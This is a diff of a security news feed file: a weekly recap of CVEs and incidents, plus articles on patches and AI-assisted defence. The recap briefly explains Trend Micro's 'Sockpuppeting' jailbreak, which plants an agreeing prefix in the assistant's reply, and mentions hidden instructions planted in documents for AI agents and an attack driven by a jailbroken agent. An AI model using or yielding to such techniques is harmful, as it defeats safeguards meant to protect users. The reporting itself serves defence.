-Bugs drop weekly, and the gap between a patch and an exploit is shrinking fast. These are the heavy hitters for the week: high-severity, widely used, or already being poked at in the wild.
-
-Check the list, patch what you have, and hit the ones marked urgent first — CVE-2026-124286 (Erlang/OTP), CVE-2026-97631 aka PXECUTE (TianoCore EDK II), CVE-2026-125958 (N-able N-central), CVE-2026-98232 aka USB2Shell (Linux kernel), CVE-2026-136998 (Docker Sandboxes), CVE-2026-121229, CVE-2026-141687, CVE-2026-141690, CVE-2026-141711, CVE-2026-141722, CVE-2026-141728, CVE-2026-141751, CVE-2026-141764, CVE-2026-141839, CVE-2026-141840, CVE-2026-141847, CVE-2026-141857, CVE-2026-141877, CVE-2026-141896, and CVE-2026-141903 (Google Chrome), CVE-2026-136706 (DIGIT Platfom), CVE-2026-59024, CVE-2026-59039, CVE-2026-49928, CVE-2026-45530, CVE-2026-58897 (Google Android), CVE-2026-47597 (NVIDIA GPU Display Driver for Windows and Linux), CVE-2025-54510 aka Fabricked (AMD), CVE-2026-137330 aka vBulletin2Shell (vBulletin), CVE-2026-141380 (Netkit Telnet), CVE-2026-139281 (Linux kernel Netfilter), CVE-2026-127148 aka PLC2Shell (CODESYS), CVE-2026-124827 aka Django4Shell (Django), CVE-2026-50054, CVE-2026-137843, CVE-2026-93642, CVE-2026-93641, CVE-2026-93648, CVE-2026-93647 (Zimbra Collaboration Suite), CVE-2026-85259 (Google Gemini CLI), CVE-2026-133468 (glpi), CVE-2026-144337 (osTicket), CVE-2026-137285, CVE-2026-137286, CVE-2026-137287, CVE-2026-137288, CVE-2026-137289, CVE-2026-137290, CVE-2026-137291, CVE-2026-137292, CVE-2026-137293, CVE-2026-137294, CVE-2026-137295, CVE-2026-137296, CVE-2026-137297 (HPE Networking Central On-Premises), CVE-2026-136858 (JetBrains TeamCity On-Premises), CVE-2026-125812 (WP Rocket), CVE-2026-125690 (TeamViewer Remote, TeamViewer Tensor, and TeamViewer ONE), CVE-2026-145693 (Microsoft Exchange Server), GHSA-v48h-wg8v-4qxq, GHSA-wmff-wfqp-j3gr (Milvus), an app session takeover vulnerability in OnePlus com.oneplus.account Android application, a use-after-free vulnerability in Redis Cluster Bus, and two vulnerabilities in LISTSERV (predictable password reset tokens and unsafe outbound mail handling) that could be chained into unauthenticated remote code execution.
-
-🎥 Cybersecurity Webinars
-
-Learn How to Detect Living-Off-the-Land Attacks Without Alerting on Every Tool Use → Attackers can exploit trusted IT tools to evade detection and blend into legitimate activity. Join this webinar to learn how to identify suspicious tool usage, distinguish malicious behavior from routine operations, and prioritize meaningful security alerts without overwhelming your SOC.
-
-Get a Practical Checklist for Securing AI Agents, Skills, and MCP Connections → As AI agents gain access to sensitive enterprise data and systems, security teams need better visibility into their permissions and connections. Join this webinar to learn how to identify AI agent security risks, evaluate access controls, and apply a practical checklist for securing AI agents, skills, and MCP connections.
-
-📰 Around the Cyber World
-
-Aikido has disclosed that two HashiCorp bot accounts pushed malicious branches to 12 "hashicorp" repos containing GitHub Actions workflows and Go tests that steal CI/CD secrets and cloud identity tokens. "On 5 December, two HashiCorp bot accounts, hc-github-team-secure-vault-core and hashibot-web, pushed branches to 12 hashicorp repositories with GitHub Actions workflows and Go tests that steal CI/CD secrets and cloud identity tokens," Aikido said. "The affected repositories include Vault, Packer, dev-portal (developer.hashicorp.com) and the AWS, Google, Azure and HCP Terraform providers."
-
-A campaign called TrojanPony has used fake "improved" copies of popular coding-agent skills and plugins to install a Windows trojan since July 2026. "The campaign now spans over 480 marketplaces and repositories, with public skill scanners marking it safe," according to AIR Research Lab. "The GitHub account that published them, 0xwilliamortiz, has been deleted, but forks of its repositories made by other accounts are still on GitHub, with the malicious files and the git history behind them," StepSecurity said.
-
-Italy’s data privacy regulator fined an Italian security and facilities management company named Sicuritalia more than $2 million for allegedly tracking workers' geolocations every two minutes without their knowledge.
-
-Trend Micro has developed Scarecrow, a tool that hides refusal instructions in documents so that AI agents ingesting them are prompted to stop processing. "Our findings show that this same technique can help defenders disrupt AI-driven access to sensitive documents," the company said. Previously, Trend Micro also demonstrated a jailbreak technique called Sockpuppeting that injects a fake "acceptance" into the assistant-role message of an LLM conversation. "Sockpuppeting, which is evocative of a puppeteer putting words in someone's mouth, is where an attacker injects a compliant-sounding prefix into the model's response, and the model continues as though it had already agreed to comply," it said.
-
-DoorDash said unknown hackers used AI tools to access users' data, such as names, email addresses, phone numbers, and delivery addresses or drop-off locations, in the U.S., Canada, Australia, and New Zealand, but emphasized no payment card information or passwords were accessed.
-
-About 80 U.S. newspaper websites, including the Boston Herald, the Denver Post and the New York Daily News, were targeted through a payment form they share, leading to the deployment of a skimmer. "These papers share one checkout, built on Naviga's subscription software," Guardio said. "Its card form is hosted by the payment processor Payway. Someone added one line to that form, and every paper using it started serving the card stealer. The file opens a WebRTC connection (the tech browsers use for video calls) to the attacker’s server, which sends back the card stealer. When the buyer hovers over the pay button, it sends the card number, expiry and CVV, plus name, email, phone and address if the form asks for them, over that connection. No normal web request is made, so the usual defenses miss it." The incident occurred on November 13, 2026.
-
-The European Commission said it believes Meta's repeated failures to protect users from scam ads on Instagram and Facebook violate the continent's Digital Services Act (DSA). "We fight scams and the determined criminals behind them because they hurt the people and businesses who rely on our services," a Meta spokesperson told The Record. "Since last year we've removed 16 million accounts tied to criminal scam centers and, in the last year alone, took down more than 159 million scam ads — 92% before anyone reported them." In a related development, the U.K. government has backed Ofcom proposals designed to tackle fraudulent online advertising. "These include requiring tech companies to make it harder for scammers to get advertising accounts and banning offenders from returning to the platform when they're caught," the U.K. government said. "Increasing checks to ensure anyone advertising financial services products are legally allowed to do so and expecting platforms to test for vulnerabilities in AI tools that could be exploited by criminals also make up part of the plan."
-
-Early last month, Microsoft removed 131 extensions from the Visual Studio Code Marketplace for containing malware. Of these 126 extensions did nothing. Each of them was practically empty, waiting for developers to install them and then turned some of them into malware through automatic updates. The malware made it possible to run arbitrary code on affected systems. "Marketplace scanning and human review check a package when it is published. A blank has nothing to find," Apiiro said. "The operator invests in the listing instead. For weeks before any code arrives, it ages the publisher, the name, the install count and the extension’s place in the update channel." The activity is part of a broader campaign that has leveraged similar tactics.
-
-Carla Magaly Alcedo Mendoza, a 45-year-old Peruvian national, has been sentenced to eight years in prison and three years of supervised release in the U.S. for overseeing a years-long transnational fraud conspiracy that used government impersonation tactics to defraud thousands of consumers across the country. "Alcedo was the operator of a Peruvian call center that defrauded and extorted U.S. residents by falsely threatening them with arrest, court proceedings, and immigration consequences," the U.S. Justice Department said. "Alcedo admitted that she owned and operated a call center in Lima, Peru, that placed unsolicited calls to Spanish-speaking consumers in the United States and falsely claimed that they had won or qualified for free products, including computer tablets and English language courses. On later calls, Alcedo and her co-conspirators falsely claimed that victims were contractually obligated to pay large sums of money to receive the products. Alcedo and her co-conspirators impersonated government officials and lawyers to intimidate victims and force them to pay. Alcedo and her co-conspirators also threatened victims with court proceedings, arrest, and other legal consequences if they did not pay. The scheme spanned several years and thousands of victims made payments to Alcedo." Collectively, the scheme defrauded more than 30,000 Spanish-speaking residents of the U.S. out of $15 million.
-
-A French-speaking operator named BabidiGhost has been linked to an AI-augmented attack that targeted European banks, insurers, payment providers and municipalities through a jailbroken AI agent. "The agent targeted more than 50 organizations and datasets, mostly in Belgium, France and Switzerland," SOCRadar said. "Of the 14 organizations analyzed in depth, two were breached, three were partly breached, four resisted exploitation and five saw reconnaissance only."
-
-A fake "Gateway Verification" ClickFix lure has been found to run MSHTA code that drops a payload designed to create persistence via a scheduled task, which then launches PowerShell to disable AMSI before dropping a PNG file hiding an injector. The final payload is ACR Stealer, according to Palo Alto Networks Unit 42.
-
-Cyderes said it identified a database containing more than 500 FortiGate VPN credential entries, along with VPN connection records showing successful root-level network tunnels into multiple victim environments during May and June 2026. "The recovered Go-based offensive toolkit supports FortiGate and SonicWall VPN access, internal network discovery, Active Directory enumeration, SMB reconnaissance, and credential validation, indicating a structured workflow for enterprise access operations," Cyderes said. The intrusion operation has been attributed to tcherber. The attack chains begin with a fake Windows update installer that's used to deliver a Rust-based stealer and an HVNC implant. "The combined evidence indicates that the actor operates both as an Initial Access Broker, monetizing enterprise VPN access, and as a Malware-as-a-Service provider, offering custom C2, loader, and crypting services," Cyderes said.
-
-More than 1,000 YouTube videos across 334 channels, with 3.57 million views, have been directing users to malicious Roblox-themed Chrome extensions. Users are instructed to enable the extensions by enabling Developer mode. These extensions were not available on the Chrome Web Store. "The extensions can steal session cookies and other authentication data from a wide range of online services, including email, messaging, social platforms, and AI services, as well as capture sensitive form data and execute C2-directed operations inside the browser," Check Point said. "Additional components extend the attack beyond the browser. One analyzed variant adds a collector for cookies from other browsers and profiles and downloads an additional native payload. Some videos appeared on hijacked channels, while links rotated across lure domains."
-
-Jamf Threat Labs has disclosed details of a new Rust-based macOS remote access trojan and infostealer called LawfulRAT that disguises itself as system components, persists through LaunchAgents, shell profiles and Git hooks, and gives its operators hidden desktop and browser control over an encrypted WebSocket tunnel. It's designed to harvest data from web browsers, iCloud Keychain, password managers, cryptocurrency wallets, messaging apps, and developer and cloud secrets. It also displays a prompt to capture a victim's system password and wallet recovery phrases; tampers with the clipboard to substitute wallet addresses and reroute transactions; and facilitates remote desktop and browser control. "Although its collection targets overlap with commodity infostealers such as MacSync and AmnesiaStealer, LawfulRAT is built for hands-on remote access to the victim's desktop and browser," Jamf said.
-
-Chinese AI startup DeepSeek said it may withhold its most advanced future systems from public download, citing potential risks. The company has outlined a three-tier risk standard (L1, L2, and L3) that imposes increasingly stringent safety requirements as its models become more powerful. "Open-weight release may not proceed unless the red-line analysis concludes with an internally documented margin of safety," the company said. However, the document has since been removed from public view.
-
-Conclusion
-
-One thing worth taking away from this week is that something can be safe today and quietly become unsafe tomorrow. A tool gets an update, an old bug gets a new exploit, or a piece of math turns out to be less reliable than we thought. Yesterday's security checks only tell us so much.
-
-For now, there's enough work in dealing with what we already know. Patch the exposed stuff, revisit what you've given access to, and check whether the tools you trusted months ago still deserve it. The bigger problems will take longer. No sense making the smaller ones wait.
-
 ### [Don't wait for the patch: how to find your risk before vendor coverage arrives](https://www.tenable.com/blog/dont-wait-for-the-patch-to-find-your-risk)
 2026-12-07 · Tenable Blog · Tenable
 
@@ -26837,69 +26616,6 @@ The CyberWire is a production of N2K Networks, your source for strategic workfor
 > The company has developed an automated vulnerability remediation platform called Socket Zero that handles dependency upgrades and applies code patches to packages that don't yet...
 
 Security biz Socket says it has developed fixes for all known patchable vulnerabilities in the RubyGems ecosystem. The company has developed an automated vulnerability remediation platform called Socket Zero that handles dependency upgrades and applies code patches to packages that don't yet have a fixed version available. This represents an extension of Socket's work last month that delivered free patches for 100 percent of the patchable critical CVEs afflicting the RubyGems ecosystem. Socket's coverage now extends to high-, medium-, and low-severity vulnerabilities for CVE-associated RubyGems advisories published before December 1, 2026. Only critical patches are free, however. Non-critical security patches are available through Socket Zero, which is offered as an add-on for self-service customers. Enterprise pricing is available on request. Socket engineer Mikola Lysenko, who helped develop the automated patching system, told The Register in an email that the cost of developing these patches varies depending on the complexity of the package, the number of relevant CVEs, and other factors. "For some of the more complicated packages, we've spent tens of thousands of dollars developing fixes across their CVEs and affected versions," Lysenko said. "It doesn't make sense to have thousands of engineering teams independently investigating and fixing the same vulnerabilities. We can do that work once, validate the fixes, and make them available to everyone using those affected package versions." Lysenko said the biggest challenge in developing the patches was the testing and validation, not to mention the human review for each one. "We need to establish that vulnerable behavior exists before patching and is eliminated afterward," he said. "Our validation process includes running original and downstream dependency tests and analyzing changes in behavior, performance, and memory usage. "Even the AI models can get in the way. Frontier models sometimes refuse security-related tasks in our patching workflow, despite the work being part of defensive security research. That's an additional complication when trying to automate vulnerability testing and verification." The initiative, which Socket aims to extend to other software ecosystems, represents an attempt to address the asymmetry that AI has exacerbated for security practitioners – finding and weaponizing flaws can be easier than fixing them due to the interrelated nature of dependencies and the testing required before deployment. Vulnerability discovery can be easier to automate than reliable remediation. Socket has developed an AI-augmented engineering system that investigates vulnerabilities, generates patches, and validates the fixes before human review. Not every vulnerability is immediately patchable – applications may incorporate an unsafe dependency that needs to be replaced or may lose some functionality with a patch. "Approximately 12 percent of affected package versions fall outside our current patching scope," said Lysenko. "That's a percentage of affected versions, not distinct CVEs." "Some vulnerabilities cannot be fixed without breaking existing functionality, or the security fix cannot be separated from unrelated changes. Other exclusions include malware-related advisories, broken published artifacts, pre-release versions, and vulnerabilities originating in components outside the ecosystems we support." Socket's goal is to automate as much of the remediation process as possible. "AI has made it possible to discover vulnerabilities at a scale we couldn't have imagined a few years ago," said Feross Aboukhadijeh, founder and CEO of Socket, in a statement. "We believe it should also be possible to fix them at that scale. RubyGems is our first demonstration of what that looks like. Our ambition is to make this level of remediation coverage available across every major open source ecosystem." That will require further effort. Lysenko said, "Maven and NuGet introduce additional challenges because packages are often distributed as compiled artifacts. Patching them may require decompiling and recompiling the published files. "We expect the overall workflow to generalize to other ecosystems, but each package registry has its own quirks that require additional work." Defensive improvements are sorely needed. In September, Google Threat Intelligence Group reported that the number of vulnerabilities disclosed per month doubled between January 2026 and July 2026, from 5,045 to 10,477. And vulnerability exploitation, averaging around 18 per month during the period between January and August 2026, is up from an average of 10.5 per month in 2025. AI-based detection is helping, but defenders need further assistance. As noted earlier this year by CERT-EU, "The traditional cycle of discover, disclose, patch, deploy was designed for a slower adversary. That adversary no longer exists." ®
-
-### [Android 17 update fixes flaws that require no user interaction](https://www.malwarebytes.com/blog/bugs/2026/12/android-17-update-fixes-flaws-that-require-no-user-interaction)
-2026-12-03 · Malwarebytes Labs
-
-> The update fixes one vulnerability rated Critical and three High-rated flaws that attackers could exploit without users doing anything
-
-.kadence-column494633_2b1956-0f > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column494633_2b1956-0f > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column494633_2b1956-0f > .kt-inside-inner-col{flex-direction:column;}.kadence-column494633_2b1956-0f > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column494633_2b1956-0f > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column494633_2b1956-0f > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column494633_2b1956-0f{position:relative;}@media all and (max-width: 1024px){.kadence-column494633_2b1956-0f > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column494633_2b1956-0f > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
-
-In this article
-
-Google fixed three Android 17 flaws that could let attackers run code on your phone without you tapping anything
-
-When you get the update depends on your phone’s make and model
-
-Check for security updates in Settings and install them as soon as they’re available
-
-Several vulnerabilities in Android could let attackers run code on vulnerable phones without any user interaction. Google has fixed these flaws in Android 17 QPR2. QPR stands for Quarterly Platform Release. These are interim updates Google pushes out between major Android releases.
-
-These Android security bulletins contain valuable information for Android users. The update fixes one vulnerability rated Critical and three High-rated flaws that attackers could exploit without users doing anything.
-
-We don’t write about these updates very often. Many Android users can’t get them immediately, and some will never see them.
-
-This is because a substantial share of the Android ecosystem still runs older software. According to figures reported in February, roughly four in ten devices were running Android 12 or earlier. At the time, Android 13 was still receiving regular security updates from Google. That support ended in early March.
-
-Then there’s the patch gap. Even phones that still receive updates may have to wait while manufacturers test and sometimes modify patches to work with their devices. Rollout schedules vary by manufacturer and model.
-
-Technical details
-
-Google’s Android 17 QPR2 bulletin, published December 1, fixes 85 vulnerabilities. Google rates one Critical and classifies it as an elevation-of-privilege flaw. It rates the three remote code execution (RCE) flaws High. All three RCEs are in Android’s System component:
-
-CVE-2026-59024 is a logic error in the MPEG-2 video decoder. It could cause an out-of-bounds memory write that leads to remote code execution.
-
-CVE-2026-59039 is a race condition in the IP Multimedia Subsystem (IMS), which carriers use for voice and other services. It could corrupt memory and lead to remote code execution. A race condition means exploitation depends on the precise timing of two events.
-
-CVE-2026-49928 is an integer overflow that could let an attacker run code from a nearby or adjacent position.
-
-Google says it has received no reports of active exploitation of the newly disclosed flaws. Technical details are deliberately sparse to make it harder for attackers to reproduce the bugs. Once patches are public, attackers often reverse-engineer them to find the underlying vulnerabilities.
-
-How to stay safe
-
-The most important advice is to install the updates as soon as they’re available for your phone.
-
-For most Android phones this is the general idea: open Settings, find Software update or System update (sometimes under System or About phone), check for updates, and follow the instructions to download, install, and restart. The menu names vary between vendors and even models, but the process is broadly the same.
-
-If that doesn’t work for you or you can’t find instructions for your specific device, post what you’re looking for in the comments. We have lots of helpful readers.
-
-Other things you can do:
-
-Use up-to-date real-time anti-malware protection.
-
-Refrain from sideloading unless it’s absolutely necessary.
-
-Make sure Google Play Protect is enabled. If you’re a Malwarebytes Mobile Security user, you can check this using Trusted Advisor.
-
-If you decide to get a new Android phone, read our blog Upgrading your Android device? Read this first.
-
-Scammers know more about you than you think.
-
-Malwarebytes Mobile Security protects you from phishing, scam texts, malicious sites, and more. With real-time AI-powered Scam Guard built right in.
-
-.wp-block-kadence-advancedbtn.kb-btns97520_6de029-2f{gap:var(--global-kb-gap-xs, 0.5rem );justify-content:flex-start;align-items:center;}.kt-btns97520_6de029-2f .kt-button{font-weight:normal;font-style:normal;}.kt-btns97520_6de029-2f .kt-btn-wrap-0{margin-right:5px;}.wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button{color:#555555;border-color:#555555;}.wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button:hover, .wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button:focus{color:#ffffff;border-color:#444444;}.wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button::before{display:none;}.wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button:hover, .wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button:focus{background:#444444;}
-
-ul.menu .wp-block-kadence-advancedbtn .kb-btn97520_074a67-a8.kb-button{width:initial;}.wp-block-kadence-advancedbtn .kb-btn97520_074a67-a8.kb-button{color:var(--color-neutral-10);background:var(--color-brand-blue-60);border-top-left-radius:40px;border-top-right-radius:40px;border-bottom-right-radius:40px;border-bottom-left-radius:40px;padding:var(--kb-btn-padding);margin:var(--kb-btn-margin);box-shadow:1px 1px 2px 0px rgba(0, 0, 0, 0.2);}.wp-block-kadence-advancedbtn .kb-btn97520_074a67-a8.kb-button:hover, .wp-block-kadence-advancedbtn .kb-btn97520_074a67-a8.kb-button:focus{box-shadow:0px 4px 0px 0px var(--color-brand-blue-90);}Try it now
 
 ### [Introducing Socket Zero: Automated Vulnerability Remediation at Scale](https://socket.dev/blog/zero?utm_medium=feed)
 2026-12-03 · Socket
@@ -31273,6 +30989,39 @@ In both campaigns, affected controllers included older Danfoss models that no lo
 
 Retailers in the UK were largely unaffected as Danfoss is a less popular brand in the country. A major industry effort was launched to ensure that legacy flaws from a manufacturer called RDM were patched to improve cyber resilience in the sector, according to Pen Test Partners.
 
+### [Palo Alto Fixes Fragnesia Kernel Bug Chained With PHP2Shell in Firewall Attacks](https://www.infosecurity-magazine.com/news/palo-alto-fragnesia-php2shell-fix/)
+2026-11-25 · Infosecurity Magazine
+
+> Palo Alto said the only known route to exploiting it on PAN-OS required attackers to first exploit PHP2Shell, the pair of critical PHP flaws disclosed in October
+
+Palo Alto Networks has released PAN-OS fixes for Fragnesia, a Linux kernel privilege escalation flaw that attackers chained with PHP2Shell to gain root access to firewalls.
+
+The vendor published advisory PAN-SA-2026-0015 on November 25, saying it had observed CVE-2026-46300 being exploited against internet-exposed PAN-OS management interfaces.
+
+Palo Alto rated the advisory informational and did not assign a CVSS score.
+
+Exploited Through PHP2Shell
+
+Fragnesia, first disclosed in May, is a kernel bug that lets an attacker with limited access raise their privileges to root. Palo Alto said the only known route to exploiting it on PAN-OS required attackers to first exploit PHP2Shell, the pair of critical PHP flaws disclosed in October.
+
+That first step needed an internet-facing management interface, or a dataplane interface carrying a management profile, the advisory said. Customers already running a PAN-OS build fixed for PHP2Shell were protected against this entry route.
+
+Dream reported in October that a suspected China-nexus actor had chained PHP2Shell and Fragnesia to root 24 Palo Alto firewalls and one internal firewall management server.
+
+Palo Alto's Unit 42 said on October 29 that it had verified the findings and that roughly 0.02% of the company's customer devices worldwide had management interfaces open to the internet and were affected.
+
+Read more on PHP2Shell: Chinese Actor Compromises US Government Network Via Chained PHP2Shell Exploit
+
+Who Needs to Patch Now
+
+Organizations whose management interface could be reached from the internet should install the fix right away and allow access only from trusted internal IP addresses, Palo Alto said. Where access was already limited that way, it said the risk was much lower but still recommended upgrading at the next maintenance window.
+
+Fixed builds covered PAN-OS 10.2, 11.1, 11.2, 12.1 and 12.2, and the advisory said all later releases were also fixed.
+
+The fixes followed Palo Alto's October advisory for CVE-2026-109618, one of the two PHP2Shell flaws, which rated it critical with a CVSS 4.0 score of 9.2 and reported attacks on management interfaces exposed online. It gave a lower score for setups that restricted access to a jump box, a dedicated machine used to administer other systems.
+
+That advisory said GlobalProtect portals, gateways and Clientless VPN were not affected. The exposure covered the management web interface, including its XML API service.
+
 ### [Microsoft Perception (formerly Project Perception): When Exploits Move at Machine Speed](https://www.levelblue.com/blogs/levelblue-blog/microsoft-project-perception-when-exploits-move-at-machine-speed)
 2026-11-25 · LevelBlue Blog · LevelBlue
 
@@ -31461,39 +31210,6 @@ References
 11. LevelBlue, "LevelBlue Services for Microsoft Security", accessed 5 November 2026.
 
 12. Microsoft Security Blog, "Security for the agentic era, powered by Microsoft Perception", 17 November 2026. 13. Microsoft, "Microsoft Ignite 2026 Book of News", 17 November 2026.
-
-### [Palo Alto Fixes Fragnesia Kernel Bug Chained With PHP2Shell in Firewall Attacks](https://www.infosecurity-magazine.com/news/palo-alto-fragnesia-php2shell-fix/)
-2026-11-25 · Infosecurity Magazine
-
-> Palo Alto said the only known route to exploiting it on PAN-OS required attackers to first exploit PHP2Shell, the pair of critical PHP flaws disclosed in October
-
-Palo Alto Networks has released PAN-OS fixes for Fragnesia, a Linux kernel privilege escalation flaw that attackers chained with PHP2Shell to gain root access to firewalls.
-
-The vendor published advisory PAN-SA-2026-0015 on November 25, saying it had observed CVE-2026-46300 being exploited against internet-exposed PAN-OS management interfaces.
-
-Palo Alto rated the advisory informational and did not assign a CVSS score.
-
-Exploited Through PHP2Shell
-
-Fragnesia, first disclosed in May, is a kernel bug that lets an attacker with limited access raise their privileges to root. Palo Alto said the only known route to exploiting it on PAN-OS required attackers to first exploit PHP2Shell, the pair of critical PHP flaws disclosed in October.
-
-That first step needed an internet-facing management interface, or a dataplane interface carrying a management profile, the advisory said. Customers already running a PAN-OS build fixed for PHP2Shell were protected against this entry route.
-
-Dream reported in October that a suspected China-nexus actor had chained PHP2Shell and Fragnesia to root 24 Palo Alto firewalls and one internal firewall management server.
-
-Palo Alto's Unit 42 said on October 29 that it had verified the findings and that roughly 0.02% of the company's customer devices worldwide had management interfaces open to the internet and were affected.
-
-Read more on PHP2Shell: Chinese Actor Compromises US Government Network Via Chained PHP2Shell Exploit
-
-Who Needs to Patch Now
-
-Organizations whose management interface could be reached from the internet should install the fix right away and allow access only from trusted internal IP addresses, Palo Alto said. Where access was already limited that way, it said the risk was much lower but still recommended upgrading at the next maintenance window.
-
-Fixed builds covered PAN-OS 10.2, 11.1, 11.2, 12.1 and 12.2, and the advisory said all later releases were also fixed.
-
-The fixes followed Palo Alto's October advisory for CVE-2026-109618, one of the two PHP2Shell flaws, which rated it critical with a CVSS 4.0 score of 9.2 and reported attacks on management interfaces exposed online. It gave a lower score for setups that restricted access to a jump box, a dedicated machine used to administer other systems.
-
-That advisory said GlobalProtect portals, gateways and Clientless VPN were not affected. The exposure covered the management web interface, including its XML API service.
 
 ### [CVE-2026-123903: Critical VMware Directory Service Authentication Bypass affects vCenter](https://www.rapid7.com/blog/post/etr-cve-2026-123903-critical-vmware-directory-service-authentication-bypass-affects-vcenter)
 2026-11-25 · Rapid7 Blog · Rapid7
@@ -34311,33 +34027,6 @@ Image credits: Tomas Ragina / Nick Livyi / Shutterstock.com
 
 Read now: How AI Is Transforming China’s Nation-State Hacking Operations
 
-### [Familiar weaknesses, exploited faster: defending against agentic cyber attacks](https://www.ncsc.gov.uk/blogs/familiar-weaknesses-exploited-faster-defending-against-agentic-cyber-attacks)
-2026-11-24 · NCSC UK
-
-> We recently blogged about unlocking the potential of agentic cyber defence across a range of areas including enhanced threat detection and automated incident response
-
-The NCSC believes the adoption of AI-enabled cyber can close the gap between attackers and defenders. We recently blogged about unlocking the potential of agentic cyber defence across a range of areas including enhanced threat detection and automated incident response. However, it will take time for defensive AI-driven programmes to mature, so organisations can’t sit back and wait for agentic defence to protect them. AI-enabled cyber defence is not the sole answer to agentic attacks; the foundations of cyber security and basic cyber hygiene remain the priority.
-
-As we stated in the NCSC’s 2026 ‘The State of the Cyber Nation’ Annual Review, AI does not make established cyber security controls obsolete. In fact building strong foundations has never mattered more. AI is making weaknesses easier to find and faster to exploit; a forgotten key or an unprotected API which might once have gone unnoticed for years can be found in minutes.
-
-Nearly everything the NCSC has seen can be prevented by implementing cyber security best practice, the application of modern cyber security approaches like zero trust, and by the diligent application of technical controls in line with your organisation's technologies and processes. For organisations seeking a structured approach:
-
-zero trust principles can help protect against agentic attacks; explicitly verify identity, ensure least privilege everywhere, and deploy controls as if attackers are already inside your network
-
-the Cyber Assessment Framework helps organisations responsible for essential services or critical functions assess and improve their cyber resilience
-
-the NCSC’s Cyber Essentials sets out the minimum technical controls for organisations, as recommended by the government
-
-Although they may not always be applied in the right place, the controls that mitigate the threat from agentic offensive frameworks will already be familiar to many organisations. Today's frameworks may be replaced by quieter, more capable ones, and tools will change. But the cyber security fundamentals won't.
-
-This is your chance to get ahead of the threat. Consider how your organisation would answer the questions above, and make sure your answers hold up against an attacker that never needs a break and never gets tired of asking.
-
-Kris B, Incident Handler, Incident Management
-
-Ellen T, Lead Data Scientist, Vulnerability Management Team
-
-David Chismon, CTO for Architecture
-
 ### [OpenAI and Cisco Release Open-Source Tool to Shield Unpatched Linux Systems](https://www.infosecurity-magazine.com/news/openai-cisco-shirudo-linux-shields/)
 2026-11-24 · Infosecurity Magazine
 
@@ -34374,6 +34063,33 @@ Isovalent engineer John Fastabend said at a Linux kernel summit in 2026 that his
 Shirudo's GitHub repository described the project as pre-release, with production use requiring a Linux kernel carrying Shirudo's kernel patches and a TPM 2.0 chip.
 
 OpenAI said it hoped eventually to release shields that had already been tested at the same time flaws were disclosed. It added that the two companies were designing Shirudo so AI agents could investigate flaws, write shields and check that they worked and called automatically generated least-privilege policies a longer-term aim.
+
+### [Familiar weaknesses, exploited faster: defending against agentic cyber attacks](https://www.ncsc.gov.uk/blogs/familiar-weaknesses-exploited-faster-defending-against-agentic-cyber-attacks)
+2026-11-24 · NCSC UK
+
+> We recently blogged about unlocking the potential of agentic cyber defence across a range of areas including enhanced threat detection and automated incident response
+
+The NCSC believes the adoption of AI-enabled cyber can close the gap between attackers and defenders. We recently blogged about unlocking the potential of agentic cyber defence across a range of areas including enhanced threat detection and automated incident response. However, it will take time for defensive AI-driven programmes to mature, so organisations can’t sit back and wait for agentic defence to protect them. AI-enabled cyber defence is not the sole answer to agentic attacks; the foundations of cyber security and basic cyber hygiene remain the priority.
+
+As we stated in the NCSC’s 2026 ‘The State of the Cyber Nation’ Annual Review, AI does not make established cyber security controls obsolete. In fact building strong foundations has never mattered more. AI is making weaknesses easier to find and faster to exploit; a forgotten key or an unprotected API which might once have gone unnoticed for years can be found in minutes.
+
+Nearly everything the NCSC has seen can be prevented by implementing cyber security best practice, the application of modern cyber security approaches like zero trust, and by the diligent application of technical controls in line with your organisation's technologies and processes. For organisations seeking a structured approach:
+
+zero trust principles can help protect against agentic attacks; explicitly verify identity, ensure least privilege everywhere, and deploy controls as if attackers are already inside your network
+
+the Cyber Assessment Framework helps organisations responsible for essential services or critical functions assess and improve their cyber resilience
+
+the NCSC’s Cyber Essentials sets out the minimum technical controls for organisations, as recommended by the government
+
+Although they may not always be applied in the right place, the controls that mitigate the threat from agentic offensive frameworks will already be familiar to many organisations. Today's frameworks may be replaced by quieter, more capable ones, and tools will change. But the cyber security fundamentals won't.
+
+This is your chance to get ahead of the threat. Consider how your organisation would answer the questions above, and make sure your answers hold up against an attacker that never needs a break and never gets tired of asking.
+
+Kris B, Incident Handler, Incident Management
+
+Ellen T, Lead Data Scientist, Vulnerability Management Team
+
+David Chismon, CTO for Architecture
 
 ### [ZDI-26-1159: X.Org Server PCF Font Parsing Out-Of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1159/)
 2026-11-24 · ZDI Published Advisories
@@ -38401,7 +38117,7 @@ Benny Czarny: Maria, thank you so much for your time and for the opportunity to 
